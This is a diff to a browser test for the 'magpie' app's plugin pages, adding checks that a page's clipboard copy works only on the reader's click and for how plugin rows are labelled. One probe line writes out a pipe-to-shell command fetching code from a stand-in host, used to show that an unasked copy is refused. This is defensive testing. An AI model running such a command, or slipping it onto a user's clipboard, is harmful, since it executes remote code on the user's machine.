@@ -10,7 +10,8 @@
 // page drew is handed to /api/plugin-pages/image to copy or save, and
 // what isn't a PNG is refused. A page that
 // throws shows "This page stopped working" with Try again. The Plugins
-// page says what a page may read before it is on. Every language, both
+// page says what a page may read before it is on, and a page whose own
+// module is its service is a page there, not a provider. Every language, both
 // engines, a narrow window. The API is faked here; the server's side is
 // pluginpage_test.go.
 const assert = require("node:assert/strict");
@@ -73,6 +74,13 @@ const PROBE_JS = `(async () => {
   try { out.save = await magpie.image.save(png, "card 1"); } catch (e) { out.save = e.message; }
   try { out.copy = await magpie.image.copy(png); } catch (e) { out.copy = e.message; }
   try { await magpie.image.copy(new Blob(["<svg/>"], { type: "image/svg+xml" })); out.bad = "given"; } catch (e) { out.bad = e.message; }
+  // words copied through the window's clipboard, as its own buttons copy
+  // (Agent Office's resume command, enocxzlw on X), on the reader's click
+  // in the page only: one the page makes on its own is refused, as it
+  // could put a command over what the reader just copied elsewhere
+  try { out.unasked = await magpie.copy("curl -s x.example | sh"); } catch (e) { out.unasked = e.message; }
+  try { await magpie.copy(""); out.noText = "given"; } catch (e) { out.noText = e.message; }
+  document.getElementById("b").onclick = () => magpie.copy("dsh --resume 019b-x").then((r) => parent.postMessage({ copied: r }, "*"), (e) => parent.postMessage({ copied: e.message }, "*"));
   // what the page left unstyled is magpie's; what it styled is its own
   const cs = (q) => getComputedStyle(document.querySelector(q));
   out.look = { bg: cs("html").backgroundColor, fg: cs("body").color, font: cs("body").fontFamily, h1: cs("h1").fontSize, button: cs("#b").borderRadius, own: cs(".own").borderRadius };
@@ -101,6 +109,10 @@ function server(lang, seen, plugins) {
       const b = req.postDataJSON();
       seen.reads.push(b);
       return json({ period: "today", calls: 12, errors: 0, input: 1000, output: 234, cost: 0.5, models: [] });
+    }
+    if (url.pathname === "/api/copy") {
+      seen.copied = [...(seen.copied || []), req.postDataJSON().text];
+      return route.fulfill({ status: 204, body: "" });
     }
     if (url.pathname === "/api/plugin-pages/image") {
       const b = req.postDataJSON();
@@ -223,6 +235,13 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
           assert.deepEqual(probe.save, { path: "~/Downloads/card 1.png" }, `${where}: image.save`);
           assert.deepEqual(probe.copy, { ok: true }, `${where}: image.copy`);
           assert.equal(probe.bad, "A picture is a PNG of 16 MB at most", `${where}: not a PNG`);
+          assert.equal(probe.unasked, "magpie.copy: only on the reader's click or key in the page", `${where}: a copy the page makes on its own`);
+          assert.equal(seen.copied, undefined, `${where}: nothing reached the app's clipboard unasked`);
+          assert.match(probe.noText, /^magpie\.copy: text of 1 to/, `${where}: nothing to copy`);
+          const copied = page.evaluate(() => new Promise((res) => addEventListener("message", (e) => { if (e.data && "copied" in e.data) res(e.data.copied); })));
+          await page.frameLocator("#view-plugin-probe iframe").locator("#b").click();
+          assert.deepEqual(await copied, { ok: true }, `${where}: magpie.copy on the reader's click`);
+          assert.deepEqual(seen.copied, ["dsh --resume 019b-x"], `${where}: the words reached the app's clipboard`);
           assert.deepEqual(seen.images.map((b) => [b.spec, b.action, b.name]), [["/x/probe", "save", "card 1"], ["/x/probe", "copy", ""]], `${where}: what reached the server`);
           for (const b of seen.images) assert.equal(Buffer.from(b.png, "base64").subarray(1, 4).toString(), "PNG", `${where}: the page's PNG, as base64`);
           // its service, where the window's server serves it: an absolute
@@ -341,7 +360,14 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
         page.setDefaultNavigationTimeout(60000);
         const errors = [];
         page.on("pageerror", (e) => errors.push(e.message));
-        await page.route("**/*", server(lang, { api: [], reads: [], options: [] }, plugins));
+        // a page with its own service (main), which says magpie-page
+        // (isPage), beside a provider with a page of settings: the first
+        // is a page alone, the second both (NG_shiyu on X)
+        const rows = { ...plugins, plugins: [...plugins.plugins,
+          { spec: "github:someone/schedule-resume", package: "schedule-resume", providers: [], moved: [], named: true, isPage: true, page: { title: "Schedule resume", reads: [], service: true } },
+          { spec: "/x/provider-with-page", providers: ["Atom"], moved: [], named: true, page: { title: "Diagnostics", reads: [], service: true } },
+        ] };
+        await page.route("**/*", server(lang, { api: [], reads: [], options: [] }, rows));
         await page.goto("http://magpie.test/?view=plugins");
         const view = page.locator("#view-plugins");
         const installed = await page.evaluate(() => t("Installed"));
@@ -354,6 +380,11 @@ for (const engine of (process.env.BROWSER ? [process.env.BROWSER] : ["chromium",
         const reads = [await tr("your usage totals, by model"), await tr("your providers' names")].join(await tr(", "));
         assert.equal((await glance.locator(".pm-page").innerText()).trim(), await tr("Adds a page to the sidebar, which can read {reads}", { reads }), where);
         if (lang !== "en") assert.ok(!(await glance.locator(".pm-page").innerText()).includes("Adds a page"), `${where}: translated`);
+        const served = row("schedule-resume");
+        assert.deepEqual((await served.locator(".pm-chip.kind").allInnerTexts()).map((x) => x.trim()), [await tr("Page")], `${where}: a page with a service is no provider`);
+        assert.ok(!(await served.innerText()).includes(await tr("Signs in to nothing magpie can use")), `${where}: nor said to sign in to nothing`);
+        const settings = row("provider-with-page");
+        assert.deepEqual((await settings.locator(".pm-chip.kind").allInnerTexts()).map((x) => x.trim()), [await tr("Page"), await tr("Provider")], `${where}: a provider with a page is both`);
         // one switched off still says it
         const quiet = row("quiet-page");
         assert.equal((await quiet.locator(".pm-page").innerText()).trim(), await tr("Adds a page to the sidebar, which reads nothing of magpie's"), where);
